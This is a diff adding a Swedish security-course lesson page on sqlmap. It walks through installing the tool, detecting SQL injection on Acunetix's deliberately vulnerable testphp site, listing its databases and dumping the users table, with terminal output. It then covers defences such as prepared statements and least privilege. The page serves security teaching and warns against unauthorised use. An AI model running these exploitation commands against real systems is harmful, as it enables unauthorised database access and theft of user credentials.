@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="sv">
+<head>
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="apple-touch-icon" href="/favicon.svg">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Lektion 15 | Vad är sqlmap? | Säkerkoll Akademi</title>
+<meta name="description" content="sqlmap automatiserar SQL-injection. Lär dig hur det letar efter sårbara parametrar, hämtar databasstrukturer och dumpar tabeller, och hur du skyddar din egen kod.">
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Fraunces:ital,opsz,wght@0,9..144,300;0,9..144,400;0,9..144,500;0,9..144,600;0,9..144,700;1,9..144,400;1,9..144,500&family=Geist:wght@300;400;500;600;700&family=Geist+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/akademi/assets/lesson.css">
+
+<style>
+.term { background: #0e1419; color: #d6d6d6; padding: 22px 26px; font-family: var(--mono); font-size: 0.9rem; line-height: 1.55; border-radius: 2px; margin: 22px 0; overflow-x: auto; border-left: 3px solid var(--accent); position: relative; }
+.term::before { content: 'mrrobot$'; position: absolute; top: 10px; right: 16px; font-size: 0.62rem; letter-spacing: 0.16em; color: rgba(214, 214, 214, 0.35); }
+.term .prompt { color: var(--accent); user-select: none; }
+.term .prompt::before { content: '$ '; }
+.term .comment { color: #6b7a8f; font-style: italic; }
+.term .out { color: #a8b0bc; }
+.term .ok { color: #6fb37f; }
+.term .danger { color: #d68b6e; }
+.term .blue { color: #8ab4d8; }
+.term pre { font-family: inherit; font-size: inherit; line-height: inherit; margin: 0; white-space: pre-wrap; }
+.warn-strong { background: rgba(214, 139, 110, 0.08); border: 1.5px solid #d68b6e; padding: 18px 22px; margin: 24px 0; border-radius: 2px; font-size: 0.96rem; color: var(--ink); position: relative; }
+.warn-strong::before { content: 'varning'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: #b85b3a; padding: 0 10px; }
+.try-this { background: rgba(199, 106, 74, 0.06); border: 1.5px solid var(--accent); padding: 24px 28px; margin: 28px 0; border-radius: 2px; position: relative; }
+.try-this::before { content: 'prova själv'; position: absolute; top: -10px; left: 22px; background: var(--bg); font-family: var(--mono); font-size: 0.66rem; letter-spacing: 0.18em; text-transform: uppercase; color: var(--accent-deep); padding: 0 10px; }
+.try-this h3 { font-family: var(--serif); font-style: italic; font-size: 1.2rem; color: var(--ink); margin-top: 0; margin-bottom: 10px; }
+.try-this p { font-size: 0.96rem; color: var(--ink-soft); margin-bottom: 12px; }
+.try-this code { font-family: var(--mono); font-size: 0.88em; background: var(--bg-alt); padding: 2px 6px; border-radius: 2px; }
+.locked-cta { margin-top: 60px; padding: 38px 36px; background: var(--bg-deep); border-top: 2px solid var(--ink); text-align: center; }
+.locked-cta h3 { font-size: 1.7rem; font-style: italic; margin-bottom: 12px; }
+.locked-cta p { color: var(--ink-soft); max-width: 50ch; margin: 0 auto 22px; }
+</style>
+  <link rel="stylesheet" href="/assets/nav.css">
+<link rel="stylesheet" href="/assets/theme.css">
+<link rel="stylesheet" href="/assets/ny.css">
+<script>try{var d=document.documentElement,l=localStorage,t=l.getItem('sk-theme');if(t==='dark'||(t==='system'&&matchMedia('(prefers-color-scheme: dark)').matches))d.setAttribute('data-theme','dark');var a=l.getItem('sk-accent');if(a)d.setAttribute('data-accent',a);var z=l.getItem('sk-text');if(z)d.setAttribute('data-text',z);if(l.getItem('sk-motion')==='reduce')d.setAttribute('data-motion','reduce')}catch(e){}</script>
+</head>
+<body>
+
+<div class="guides"></div>
+
+<nav class="top">
+  <div class="nav-inner">
+    <a href="/" class="logo">
+      <span class="logo-mark"></span>
+      <span>Säkerkoll</span>
+    </a>
+    <button class="nav-toggle" id="nav-toggle" aria-label="Meny" aria-expanded="false">
+      <span></span><span></span><span></span>
+    </button>
+    <div class="nav-links" id="nav-links">
+      <a href="/akademi">Akademi</a>
+      <a href="/community">Community</a>
+      <a href="/konvertera">Konvertera</a>
+      <a href="/#pro">Pro</a>
+      <div class="nav-dd" id="nav-dd">
+        <button type="button" class="nav-dd-btn" id="nav-dd-btn" aria-expanded="false" aria-haspopup="true">Verktyg <span class="dd-caret" aria-hidden="true">▾</span></button>
+        <div class="nav-dd-menu" id="nav-dd-menu">
+          <a href="/generator">Lösenordsgenerator</a>
+          <a href="/krypterad-lapp">Krypterad lapp</a>
+          <a href="/url-koll">URL-koll</a>
+          <a href="/quiz">Säkerhetsquiz</a>
+        </div>
+      </div>
+      <a href="/om">Om oss</a>
+      <a class="nav-login" id="nav-login" href="/akademi/logga-in">Logga in</a>
+    </div>
+  </div>
+</nav>
+
+<div class="account-strip" id="account-strip">
+  <div class="inner">
+    <div class="left">
+      <span class="dot"></span>
+      <span id="acc-label">akademin körs anonymt, inget sparas</span>
+      <span class="progress" id="acc-progress"></span>
+    </div>
+    <div><a id="acc-action" href="/akademi/logga-in">skapa kontonummer →</a></div>
+  </div>
+</div>
+
+<section class="crumb">
+  <div class="container-narrow">
+    <div class="crumb-row">
+      <a href="/akademi">Akademin</a>
+      <span class="sep">/</span>
+      <span class="here">Lektion 15, sqlmap</span>
+    </div>
+  </div>
+</section>
+
+<section class="lesson-hero">
+  <div class="container-narrow">
+    <span class="eyebrow">lektion 15 · exploit</span>
+    <h1 style="margin-top:18px;">Vad är <em>sqlmap?</em></h1>
+    <p class="sub">SQL-injection är en av de äldsta och allvarligaste sårbarheterna inom webb. sqlmap är verktyget som automatiskt hittar och utnyttjar dem. Lär dig vad det gör, och hur du skyddar din egen kod.</p>
+  </div>
+</section>
+
+<article class="lesson-body track-pane on">
+  <div class="container-narrow">
+
+    <p class="lead">SQL-injection händer när en webbapp tar emot text från användaren och skickar in den rakt i en databasfråga, utan att rensa den först. En angripare kan då "smita ut" från det textfält den var tänkt för, och köra egna SQL-kommandon mot databasen. Resultatet: läsa data, ändra data, ibland ta över hela servern.</p>
+
+    <div class="warn-strong">
+      <strong>Bara för utbildning.</strong> sqlmap är ett aktivt angreppsverktyg. Att köra det mot en sajt utan tillstånd är dataintrång, punkt slut. Använd det bara mot: <code>testphp.vulnweb.com</code> (Acunetix officiella testmål), DVWA / OWASP Juice Shop i Docker, HackTheBox / TryHackMe-labb, eller sajter i bug bounty-program där SQLi är inom scope.
+    </div>
+
+    <h2><span class="section-num">01</span>Vad sqlmap egentligen är</h2>
+    <p>sqlmap är skrivet i Python och är öppen källkod. Det automatiserar hela kedjan:</p>
+    <ul>
+      <li><strong>Detektion</strong>: testar om en parameter är sårbar för SQLi</li>
+      <li><strong>Identifikation</strong>: vilken DBMS körs (MySQL, PostgreSQL, MSSQL, Oracle, SQLite...)</li>
+      <li><strong>Exploit</strong>: hämtar databaser, tabeller, kolumner, rader</li>
+      <li><strong>Post-exploit</strong>: i värsta fall: läsa filer från servern, lägga upp en webshell</li>
+    </ul>
+
+    <p>Det stödjer alla större databasmotorer och alla SQLi-tekniker som finns dokumenterade: boolean-based, time-based, error-based, UNION-based, stacked queries, out-of-band.</p>
+
+    <h2><span class="section-num">02</span>Installation</h2>
+
+    <p><strong>Linux:</strong></p>
+    <div class="term">
+      <pre><span class="prompt"></span>sudo apt install sqlmap
+<span class="prompt"></span>sqlmap --version
+<span class="out">1.7.11</span></pre>
+    </div>
+
+    <p><strong>macOS / Windows:</strong></p>
+    <div class="term">
+      <pre><span class="prompt"></span>pip install sqlmap
+
+<span class="comment"># eller klona från GitHub</span>
+<span class="prompt"></span>git clone https://github.com/sqlmapproject/sqlmap
+<span class="prompt"></span>cd sqlmap
+<span class="prompt"></span>python sqlmap.py --version</pre>
+    </div>
+
+    <h2><span class="section-num">03</span>Ditt första scan</h2>
+    <p>Acunetix testphp har en URL där <code>cat</code>-parametern är medvetet sårbar för SQLi, perfekt övning:</p>
+
+    <div class="term">
+      <pre><span class="prompt"></span>sqlmap -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --batch
+
+<span class="out">[INFO] testing connection to the target URL
+[INFO] testing if the target URL content is stable
+[INFO] testing if GET parameter 'cat' is dynamic
+[INFO] heuristic (basic) test shows that GET parameter 'cat' might be injectable
+[INFO] testing for SQL injection on GET parameter 'cat'
+[INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'</span>
+<span class="ok">[INFO] GET parameter 'cat' appears to be 'AND boolean-based blind' injectable
+[INFO] testing 'MySQL UNION query (NULL) - 1 to 20 columns'
+[INFO] GET parameter 'cat' is 'MySQL UNION query' injectable</span>
+
+<span class="ok">sqlmap identified the following injection point(s) with a total of 47 HTTP(s) requests:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 5234=5234
+---</span>
+
+<span class="out">[INFO] the back-end DBMS is MySQL
+web application technology: Nginx, PHP 5.6.40
+back-end DBMS: MySQL &gt;= 5.6</span></pre>
+    </div>
+
+    <p>Parametern <code>cat</code> är alltså sårbar. Bakomliggande databas är MySQL. Nu kan vi börja gräva.</p>
+
+    <h2><span class="section-num">04</span>Hämta data</h2>
+
+    <p><strong>Lista alla databaser:</strong></p>
+    <div class="term">
+      <pre><span class="prompt"></span>sqlmap -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --dbs --batch
+
+<span class="ok">available databases [2]:
+[*] acuart
+[*] information_schema</span></pre>
+    </div>
+
+    <p><strong>Lista tabellerna i en databas:</strong></p>
+    <div class="term">
+      <pre><span class="prompt"></span>sqlmap -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart --tables --batch
+
+<span class="ok">Database: acuart
+[8 tables]
++-----------+
+| artists   |
+| carts     |
+| categ     |
+| featured  |
+| guestbook |
+| pictures  |
+| products  |
+| users     |</span>
+<span class="ok">+-----------+</span></pre>
+    </div>
+
+    <p><strong>Dumpa en hel tabell:</strong></p>
+    <div class="term">
+      <pre><span class="prompt"></span>sqlmap -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users --dump --batch
+
+<span class="ok">Database: acuart
+Table: users
++----+-------+----------+-----------+
+| id | uname | pass     | email     |
++----+-------+----------+-----------+
+| 1  | test  | test     | em@em.com |</span>
+<span class="ok">+----+-------+----------+-----------+</span></pre>
+    </div>
+
+    <h2><span class="section-num">05</span>Vanliga flaggor</h2>
+    <ul>
+      <li><code>-u "URL"</code>, målet (kom ihåg citattecken om URL:en har <code>?</code> eller <code>&amp;</code>)</li>
+      <li><code>--batch</code>, säg "ja" till alla frågor automatiskt; bra för övning</li>
+      <li><code>--dbs</code>, lista databaser</li>
+      <li><code>-D namn --tables</code>, lista tabeller i en databas</li>
+      <li><code>-D namn -T tabell --columns</code>, lista kolumner</li>
+      <li><code>-D namn -T tabell --dump</code>, hämta all data</li>
+      <li><code>--level</code> 1–5, hur djupt sqlmap testar (default 1; 5 testar mer parametrar)</li>
+      <li><code>--risk</code> 1–3, hur "farliga" tester (3 kan göra destructive queries)</li>
+      <li><code>--data "param=val"</code>, POST-data istället för GET</li>
+      <li><code>--cookie "PHPSESSID=abc"</code>, skicka med en cookie (för inloggat scan)</li>
+    </ul>
+
+    <h2><span class="section-num">06</span>Hur du skyddar dig som utvecklare</h2>
+    <p>SQLi är ett <em>löst</em> problem, om du gör rätt från början:</p>
+    <ul>
+      <li><strong>Använd prepared statements / parameterized queries.</strong> All modern databasdrivare har dem. Användarinput hamnar i en variabel som <em>aldrig</em> tolkas som SQL.</li>
+      <li><strong>Använd en ORM</strong> (Sequelize, SQLAlchemy, Prisma, Eloquent...). De parameteriserar automatiskt.</li>
+      <li><strong>Princip om minsta möjliga rättigheter</strong>: appens databaskonto ska bara ha SELECT på de tabeller den behöver, inget mer.</li>
+      <li><strong>Web Application Firewall (WAF)</strong> kan filtrera typiska SQLi-payloads, men förlitar dig inte bara på den.</li>
+    </ul>
+
+    <h2><span class="section-num">07</span>Vad du lärt dig</h2>
+    <ul>
+      <li>SQL-injection = användarinput hamnar rakt in i en SQL-fråga</li>
+      <li>sqlmap automatiserar detektion → identifiering → exploit</li>
+      <li>Grundkommando: <code>sqlmap -u "URL" --batch</code></li>
+      <li>Försvar: prepared statements (i princip alltid)</li>
+      <li>Övningsmål: <code>testphp.vulnweb.com</code> + DVWA i Docker</li>
+    </ul>
+
+    <div class="try-this">
+      <h3>Övning: full attack-kedja mot testphp</h3>
+      <p>1. Kör <code>sqlmap -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --batch</code>, bekräfta att <code>cat</code> är sårbar.</p>
+      <p>2. Lägg till <code>--dbs</code> för att lista alla databaser på servern.</p>
+      <p>3. Lista tabeller i databasen <code>acuart</code>: <code>-D acuart --tables</code>.</p>
+      <p>4. Dumpa tabellen <code>users</code>: <code>-D acuart -T users --dump</code>.</p>
+      <p>5. Reflektera: om en riktig sajt hade samma bugg så skulle du nu ha alla användarnamn och lösenord. Sätt upp DVWA i Docker (<code>docker run -p 80:80 vulnerables/web-dvwa</code>) och prova samma sak lokalt, där kan du också titta i koden och se exakt vilken rad som orsakar buggen.</p>
+    </div>
+
+  </div>
+</article>
+
+<section>
+  <div class="container-narrow">
+    <div class="locked-cta">
+      <h3>Du kan nu <em>identifiera SQL-injection</em>.</h3>
+      <p>Tillbaka till lösenord nu. Nästa lektion: John the Ripper, den klassiska lösenordskrackaren som funnits sedan 1996 och fortfarande används överallt.</p>
+      <a class="btn" href="/akademi/lektion-16">
+        Nästa: John the Ripper
+        <span class="arrow">→</span>
+      </a>
+    </div>
+  </div>
+</section>
+
+<footer class="fot">
+  <div class="wrap-fot">
+    <div class="fot-grid">
+      <div>
+        <a href="/" class="logo"><span class="logo-mark"></span>Säkerkoll</a>
+        <p>Säkerhetsverktyg för vanligt folk. Utan reklam, utan spårare, utan konton du inte bett om.</p>
+      </div>
+      <div><h4>Verktyg</h4><ul>
+        <li><a class="nav-link" href="/">Lösenordskoll</a></li>
+        <li><a class="nav-link" href="/konvertera">Konvertera filer</a></li>
+        <li><a class="nav-link" href="/krypterad-lapp">Krypterad lapp</a></li>
+        <li><a class="nav-link" href="/url-koll">URL-koll</a></li>
+      </ul></div>
+      <div><h4>Lär dig</h4><ul>
+        <li><a class="nav-link" href="/#lar-dig">Akademin</a></li>
+        <li><a class="nav-link" href="/community">Communityt</a></li>
+        <li><a class="nav-link" href="/quiz">Säkerhetsquiz</a></li>
+      </ul></div>
+      <div><h4>Säkerkoll</h4><ul>
+        <li><a class="nav-link" href="/#pro">Pro</a></li>
+        <li><a class="nav-link" href="/om">Om oss</a></li>
+        <li><a class="nav-link" href="/integritet">Integritet</a></li>
+      </ul></div>
+    </div>
+    <div class="fot-rad">
+      <span>Byggd i Sverige. Din data stannar hos dig.</span>
+      <span>Webb av <a class="nav-link" href="https://skribia.com">Skribia</a></span>
+    </div>
+  </div>
+</footer>
+
+<script src="/akademi/assets/auth.js"></script>
+<script src="/akademi/assets/lesson.js"></script>
+<script>
+SakerkollLesson.init({});
+</script>
+<script defer src="/assets/pro-nav.js"></script>
+<script defer src="/assets/ny.js"></script>
+</body>
+</html>
